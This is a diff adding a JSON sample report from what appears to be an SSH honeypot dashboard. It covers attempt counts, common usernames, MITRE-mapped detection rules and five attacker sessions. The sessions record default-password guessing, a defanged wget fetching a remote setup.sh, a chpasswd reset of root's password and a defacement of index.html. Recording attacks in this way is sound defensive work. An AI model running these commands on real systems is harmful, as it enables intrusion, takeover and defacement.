@@ -1,0 +1,356 @@
+{
+ "schema": 1,
+ "mode": "sample",
+ "delay_hours": 24,
+ "totals": {
+  "attempts": 2300,
+  "sessions": 743,
+  "accepted": 17,
+  "alerts": 60
+ },
+ "daily": [
+  {
+   "date": "2026-12-11",
+   "attempts": 112
+  },
+  {
+   "date": "2026-12-12",
+   "attempts": 148
+  },
+  {
+   "date": "2026-12-13",
+   "attempts": 97
+  },
+  {
+   "date": "2026-12-14",
+   "attempts": 131
+  },
+  {
+   "date": "2026-12-15",
+   "attempts": 264
+  },
+  {
+   "date": "2026-12-16",
+   "attempts": 188
+  },
+  {
+   "date": "2026-12-17",
+   "attempts": 120
+  },
+  {
+   "date": "2026-12-18",
+   "attempts": 143
+  },
+  {
+   "date": "2026-12-19",
+   "attempts": 109
+  },
+  {
+   "date": "2026-12-20",
+   "attempts": 351
+  },
+  {
+   "date": "2026-12-21",
+   "attempts": 226
+  },
+  {
+   "date": "2026-12-22",
+   "attempts": 137
+  },
+  {
+   "date": "2026-12-23",
+   "attempts": 118
+  },
+  {
+   "date": "2026-12-24",
+   "attempts": 156
+  }
+ ],
+ "usernames": [
+  {
+   "name": "root",
+   "attempts": 961
+  },
+  {
+   "name": "admin",
+   "attempts": 402
+  },
+  {
+   "name": "ubuntu",
+   "attempts": 173
+  },
+  {
+   "name": "test",
+   "attempts": 139
+  },
+  {
+   "name": "user",
+   "attempts": 118
+  },
+  {
+   "name": "oracle",
+   "attempts": 86
+  },
+  {
+   "name": "postgres",
+   "attempts": 74
+  },
+  {
+   "name": "git",
+   "attempts": 51
+  }
+ ],
+ "usernames_hidden": 296,
+ "rules": [
+  {
+   "rule": "ssh_bruteforce",
+   "name": "Brute force",
+   "technique": "T1110.001",
+   "technique_name": "Password Guessing",
+   "alerts": 31
+  },
+  {
+   "rule": "login_then_commands",
+   "name": "Login, then commands",
+   "technique": "T1059.004",
+   "technique_name": "Unix Shell",
+   "alerts": 14
+  },
+  {
+   "rule": "many_usernames",
+   "name": "One source, many usernames",
+   "technique": "T1110",
+   "technique_name": "Brute Force",
+   "alerts": 9
+  },
+  {
+   "rule": "download_attempt",
+   "name": "Attempted download",
+   "technique": "T1105",
+   "technique_name": "Ingress Tool Transfer",
+   "alerts": 6
+  }
+ ],
+ "sessions": [
+  {
+   "id": "sample-01",
+   "started_at": "2026-12-24T03:12:08Z",
+   "duration_s": 41,
+   "source": "203.0.113.x",
+   "alerts": [
+    "ssh_bruteforce",
+    "login_then_commands",
+    "download_attempt"
+   ],
+   "steps": [
+    {
+     "at": 1,
+     "kind": "login",
+     "username": "root",
+     "password": "123456",
+     "accepted": false
+    },
+    {
+     "at": 3,
+     "kind": "login",
+     "username": "root",
+     "password": "root",
+     "accepted": false
+    },
+    {
+     "at": 5,
+     "kind": "login",
+     "username": "root",
+     "password": "12345678",
+     "accepted": false
+    },
+    {
+     "at": 7,
+     "kind": "login",
+     "username": "root",
+     "password": "qwerty",
+     "accepted": false
+    },
+    {
+     "at": 9,
+     "kind": "login",
+     "username": "root",
+     "password": null,
+     "accepted": false
+    },
+    {
+     "at": 12,
+     "kind": "login",
+     "username": "root",
+     "password": "password",
+     "accepted": true
+    },
+    {
+     "at": 14,
+     "kind": "command",
+     "text": "uname -a"
+    },
+    {
+     "at": 17,
+     "kind": "command",
+     "text": "cat /proc/cpuinfo | grep model"
+    },
+    {
+     "at": 23,
+     "kind": "command",
+     "text": "wget hxxp://198[.]51[.]100[.]x/setup.sh"
+    },
+    {
+     "at": 24,
+     "kind": "download",
+     "text": "hxxp://198[.]51[.]100[.]x/setup.sh"
+    }
+   ]
+  },
+  {
+   "id": "sample-02",
+   "started_at": "2026-12-23T18:40:55Z",
+   "duration_s": 28,
+   "source": "198.51.100.x",
+   "alerts": [
+    "ssh_bruteforce",
+    "many_usernames"
+   ],
+   "steps": [
+    {
+     "at": 1,
+     "kind": "login",
+     "username": "ubuntu",
+     "password": "ubuntu",
+     "accepted": false
+    },
+    {
+     "at": 4,
+     "kind": "login",
+     "username": "oracle",
+     "password": "oracle",
+     "accepted": false
+    },
+    {
+     "at": 7,
+     "kind": "login",
+     "username": "postgres",
+     "password": "postgres",
+     "accepted": false
+    },
+    {
+     "at": 11,
+     "kind": "login",
+     "username": "test",
+     "password": "test",
+     "accepted": false
+    },
+    {
+     "at": 15,
+     "kind": "login",
+     "username": "git",
+     "password": "123456",
+     "accepted": false
+    },
+    {
+     "at": 19,
+     "kind": "login",
+     "username": "user",
+     "password": null,
+     "accepted": false
+    },
+    {
+     "at": 24,
+     "kind": "login",
+     "username": null,
+     "password": null,
+     "accepted": false
+    }
+   ]
+  },
+  {
+   "id": "sample-03",
+   "started_at": "2026-12-22T09:05:31Z",
+   "duration_s": 66,
+   "source": "192.0.2.x",
+   "alerts": [
+    "login_then_commands"
+   ],
+   "steps": [
+    {
+     "at": 2,
+     "kind": "login",
+     "username": "admin",
+     "password": "admin",
+     "accepted": true
+    },
+    {
+     "at": 9,
+     "kind": "command",
+     "text": "id"
+    },
+    {
+     "at": 21,
+     "kind": "command",
+     "text": "ls -la /home"
+    },
+    {
+     "at": 38,
+     "kind": "command",
+     "text": "echo \"root:[hidden]\" | chpasswd"
+    },
+    {
+     "at": 60,
+     "kind": "command",
+     "text": "exit"
+    }
+   ]
+  },
+  {
+   "id": "sample-04",
+   "started_at": "2026-12-20T22:17:02Z",
+   "duration_s": 19,
+   "source": "203.0.113.x",
+   "alerts": [
+    "login_then_commands"
+   ],
+   "steps": [
+    {
+     "at": 1,
+     "kind": "login",
+     "username": "root",
+     "password": "admin",
+     "accepted": true
+    },
+    {
+     "at": 6,
+     "kind": "command",
+     "text": "echo '<script>alert(\"hello\")</script>' > /var/www/html/index.html"
+    }
+   ]
+  },
+  {
+   "id": "sample-05",
+   "started_at": "2026-12-20T14:51:44Z",
+   "duration_s": 7,
+   "source": "198.51.100.x",
+   "alerts": [],
+   "steps": [
+    {
+     "at": 2,
+     "kind": "login",
+     "username": "admin",
+     "password": null,
+     "accepted": false
+    },
+    {
+     "at": 5,
+     "kind": "login",
+     "username": "admin",
+     "password": null,
+     "accepted": false
+    }
+   ]
+  }
+ ]
+}
